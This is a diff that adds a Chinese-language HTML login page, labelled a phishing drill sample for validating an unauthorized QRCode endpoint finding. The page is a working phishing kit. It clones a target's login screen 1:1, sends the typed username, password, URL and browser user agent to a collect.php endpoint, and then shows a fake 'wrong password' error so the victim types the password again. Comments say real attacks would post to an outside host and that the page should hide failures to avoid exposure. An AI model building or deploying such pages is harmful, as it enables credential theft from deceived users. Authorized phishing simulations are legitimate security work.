@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>系统登录</title>
+<!--
+  ============================================================
+  钓鱼演练样本（PHISHING DEMO）
+  用途：F-01 未授权 QRCode 接口的可利用性验证 —— 高保真克隆登录页
+  范围：仅本地/内网演练，收件人会话数据只落在本文件同目录 collect.php
+  ============================================================
+-->
+<style>
+:root{--bg:#2d3a4b;--panel:#283443;--line:rgba(255,255,255,.1);--txt:#eee;--sub:#889aa4;--blue:#409EFF}
+*{box-sizing:border-box}
+html,body{margin:0;height:100%}
+body{
+  background:#2d3a4b;
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei",Arial,sans-serif;
+  display:flex;align-items:flex-start;justify-content:center;
+}
+.login-container{position:fixed;inset:0;width:100%;height:100%;background-color:#2d3a4b}
+.login-form{
+  position:absolute;left:0;right:0;width:520px;max-width:100%;
+  padding:35px 35px 15px;margin:120px auto;
+}
+.title-container{position:relative}
+.title-container .title{font-size:26px;color:#eee;margin:0 auto 40px;text-align:center;font-weight:700}
+.form-item{
+  border:1px solid rgba(255,255,255,.1);background:rgba(0,0,0,.1);
+  border-radius:5px;color:#454545;margin-bottom:22px;position:relative;
+  display:flex;align-items:center;height:47px;
+}
+.form-item.focus{border-color:#409EFF}
+.svg-container{padding:6px 5px 6px 15px;color:#889aa4;vertical-align:middle;width:30px;display:inline-block;flex:0 0 auto}
+.svg-container svg{width:16px;height:16px;fill:currentColor;display:block}
+.el-input{display:inline-block;height:47px;width:85%}
+.el-input input{
+  background:transparent;border:0;-webkit-appearance:none;border-radius:0;
+  padding:12px 5px 12px 15px;color:#eee;height:47px;caret-color:#fff;
+  width:100%;font-size:14px;outline:none;
+}
+.el-input input::placeholder{color:#9aa5b1}
+.el-input input:-webkit-autofill{-webkit-box-shadow:0 0 0 1000px #283443 inset!important;-webkit-text-fill-color:#fff!important}
+.show-pwd{
+  position:absolute;right:10px;top:7px;font-size:16px;color:#889aa4;
+  cursor:pointer;user-select:none;line-height:33px;
+}
+.btn{
+  width:100%;margin-bottom:30px;height:40px;border:0;border-radius:4px;
+  background:#409EFF;color:#fff;font-size:14px;cursor:pointer;
+  transition:background .15s;
+}
+.btn:hover{background:#66b1ff}
+.btn:disabled{background:#7fb8e8;cursor:not-allowed}
+.msg{font-size:13px;color:#f56c6c;height:18px;margin:-12px 0 14px;text-align:left;padding-left:2px}
+.msg.ok{color:#67c23a}
+.mask{position:fixed;inset:0;background:rgba(0,0,0,.55);display:none;align-items:center;justify-content:center}
+.mask.on{display:flex}
+.card{background:#fff;border-radius:6px;padding:26px 30px;width:340px;text-align:center;color:#303133}
+.card h4{margin:0 0 10px;font-size:17px}
+.card p{margin:0 0 6px;font-size:13px;color:#606266;word-break:break-all}
+.card .spin{width:26px;height:26px;border:3px solid #e4e7ed;border-top-color:#409EFF;border-radius:50%;margin:0 auto 14px;animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.foot{position:fixed;left:0;right:0;bottom:18px;text-align:center;font-size:12px;color:#6f7d8c}
+</style>
+</head>
+<body>
+<div class="login-container">
+  <form class="login-form" id="f" autocomplete="on" onsubmit="return false">
+    <div class="title-container"><h3 class="title">系统登录</h3></div>
+
+    <div class="form-item" id="u-item">
+      <span class="svg-container">
+        <svg viewBox="0 0 128 128"><use href="#icon-user"/></svg>
+      </span>
+      <div class="el-input">
+        <input type="text" name="username" id="u" placeholder="请输入用户名" autocomplete="on">
+      </div>
+    </div>
+
+    <div class="form-item" id="p-item">
+      <span class="svg-container">
+        <svg viewBox="0 0 128 128"><use href="#icon-password"/></svg>
+      </span>
+      <div class="el-input">
+        <input type="password" name="password" id="p" placeholder="请输入密码" autocomplete="on">
+      </div>
+      <span class="show-pwd" id="eye">👁</span>
+    </div>
+
+    <div class="msg" id="msg"></div>
+    <button class="btn" id="btn" type="button">登录</button>
+  </form>
+</div>
+
+<div class="mask" id="mask">
+  <div class="card">
+    <div class="spin"></div>
+    <h4>正在验证身份…</h4>
+    <p id="card-line">请稍候</p>
+  </div>
+</div>
+
+<div class="foot">演练样本 · 非真实系统</div>
+
+<!-- SVG sprite：从目标首页 index.html 原样复制，视觉 1:1 -->
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" style="position:absolute;width:0;height:0" id="__SVG_SPRITE_NODE__">
+<symbol viewBox="0 0 128 128" id="icon-user"><path d="M63.444 64.996c20.633 0 37.359-14.308 37.359-31.953 0-17.649-16.726-31.952-37.359-31.952-20.631 0-37.36 14.303-37.358 31.952 0 17.645 16.727 31.953 37.359 31.953zM80.57 75.65H49.434c-26.652 0-48.26 18.477-48.26 41.27v2.664c0 9.316 21.608 9.325 48.26 9.325H80.57c26.649 0 48.256-.344 48.256-9.325v-2.663c0-22.794-21.605-41.271-48.256-41.271z"/></symbol>
+<symbol viewBox="0 0 128 128" id="icon-password"><path d="M108.8 44.322H89.6v-5.36c0-9.04-3.308-24.163-25.6-24.163-23.145 0-25.6 16.881-25.6 24.162v5.361H19.2v-5.36C19.2 15.281 36.798 0 64 0c27.202 0 44.8 15.281 44.8 38.961v5.361zm-32 39.356c0-5.44-5.763-9.832-12.8-9.832-7.037 0-12.8 4.392-12.8 9.832 0 3.682 2.567 6.808 6.407 8.477v11.205c0 2.718 2.875 4.962 6.4 4.962 3.524 0 6.4-2.244 6.4-4.962V92.155c3.833-1.669 6.393-4.795 6.393-8.477zM128 64v49.201c0 8.158-8.645 14.799-19.2 14.799H19.2C8.651 128 0 121.359 0 113.201V64c0-8.153 8.645-14.799 19.2-14.799h89.6c10.555 0 19.2 6.646 19.2 14.799z"/></symbol>
+<symbol viewBox="0 0 128 64" id="icon-eye"><path d="M127.072 7.994c1.37-2.208.914-5.152-.914-6.87-2.056-1.717-4.797-1.226-6.396.982-.229.245-25.586 32.382-55.74 32.382-29.24 0-55.74-32.382-55.968-32.627-1.6-1.963-4.57-2.208-6.397-.49C-.17 3.086-.399 6.275 1.2 8.238c.457.736 5.94 7.36 14.62 14.72L4.17 35.96c-1.828 1.963-1.6 5.152.228 6.87.457.98 1.6 1.471 2.742 1.471s2.284-.49 3.198-1.472l12.564-13.983c5.94 4.416 13.021 8.587 20.788 11.53l-4.797 17.418c-.685 2.699.686 5.397 3.198 6.133h1.37c2.057 0 3.884-1.472 4.341-3.68L52.6 42.83c3.655.736 7.538 1.227 11.422 1.227 3.883 0 7.767-.49 11.422-1.227l4.797 17.173c.457 2.208 2.513 3.68 4.34 3.68.457 0 .914 0 1.143-.246 2.513-.736 3.883-3.434 3.198-6.133l-4.797-17.172c7.767-2.944 14.848-7.114 20.788-11.53l12.336 13.738c.913.981 2.056 1.472 3.198 1.472s2.284-.49 3.198-1.472c1.828-1.963 1.828-4.906.228-6.87l-11.65-13.001c9.366-7.36 14.849-14.474 14.849-14.474z"/></symbol>
+</svg>
+
+<script>
+/* ============ 与目标前端一致的交互行为 ============ */
+(function () {
+  var u = document.getElementById('u'),
+      p = document.getElementById('p'),
+      eye = document.getElementById('eye'),
+      btn = document.getElementById('btn'),
+      msg = document.getElementById('msg'),
+      mask = document.getElementById('mask'),
+      cardLine = document.getElementById('card-line');
+
+  // 复刻目标页的前端校验：username.length<5 / password.length<5 直接拦
+  function validate() {
+    if (u.value.trim().length < 5) { show('用户名不能少于5位'); return false; }
+    if (p.value.length < 5) { show('用户密码不能少于5位'); return false; }
+    return true;
+  }
+  function show(t, ok) {
+    msg.textContent = t || '';
+    msg.className = 'msg' + (ok ? ' ok' : '');
+  }
+
+  eye.onclick = function () {
+    p.type = p.type === 'password' ? 'text' : 'password';
+  };
+
+  ['u', 'p'].forEach(function (id) {
+    var el = document.getElementById(id),
+        item = document.getElementById(id + '-item');
+    el.addEventListener('focus', function () { item.classList.add('focus'); });
+    el.addEventListener('blur', function () { item.classList.remove('focus'); });
+    el.addEventListener('keydown', function (e) { if (e.key === 'Enter') btn.click(); });
+  });
+
+  btn.onclick = function () {
+    if (!validate()) return;
+    btn.disabled = true;
+    show('');
+    cardLine.textContent = '账号 ' + u.value.trim();
+    mask.classList.add('on');
+
+    // 把凭据打到本地采集点（演练用；真实攻击会 POST 到外部）
+    var body = 'username=' + encodeURIComponent(u.value.trim()) +
+               '&password=' + encodeURIComponent(p.value) +
+               '&origin=' + encodeURIComponent(location.href) +
+               '&ua=' + encodeURIComponent(navigator.userAgent) +
+               '&ts=' + Date.now();
+
+    fetch('collect.php', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: body
+    }).then(function () {}).catch(function () {
+      // 采集点不可达也要把流程演完，避免暴露
+    });
+
+    // 复刻目标的失败文案，让受害者以为「只是密码错了」，会再试一次
+    setTimeout(function () {
+      mask.classList.remove('on');
+      btn.disabled = false;
+      show('用户账号密码错误');
+      p.value = '';
+    }, 1600);
+  };
+})();
+</script>
+</body>
+</html>
